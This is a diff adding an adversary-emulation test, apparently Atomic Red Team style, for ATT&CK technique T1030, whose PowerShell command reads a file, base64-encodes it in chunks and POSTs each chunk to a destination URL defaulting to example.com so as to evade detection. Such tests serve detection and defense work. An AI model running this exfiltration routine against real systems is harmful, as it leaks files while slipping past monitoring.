@@ -1,0 +1,26 @@
+technique_id: T1030
+name: Data Transfer Size Limits
+platform: windows
+tests:
+- name: Network-Based Data Transfer in Small Chunks
+  description: Simulate transferring data over a network in small chunks to evade
+    detection.
+  command: "$file = [System.IO.File]::OpenRead(#{source_file_path})\n$chunkSize =\
+    \ #{chunk_size} * 1KB\n$buffer = New-Object Byte[] $chunkSize\n\nwhile ($bytesRead\
+    \ = $file.Read($buffer, 0, $buffer.Length)) {\n    $encodedChunk = [Convert]::ToBase64String($buffer,\
+    \ 0, $bytesRead)\n    Invoke-WebRequest -Uri #{destination_url} -Method Post -Body\
+    \ $encodedChunk\n}\n$file.Close()\n"
+  cleanup: ''
+  input_arguments:
+    source_file_path:
+      description: Path to the source file to transfer.
+      type: path
+      default: '[User specified]'
+    destination_url:
+      description: URL of the destination server.
+      type: url
+      default: http://example.com
+    chunk_size:
+      description: Size of each data chunk (in KB).
+      type: integer
+      default: '1024'
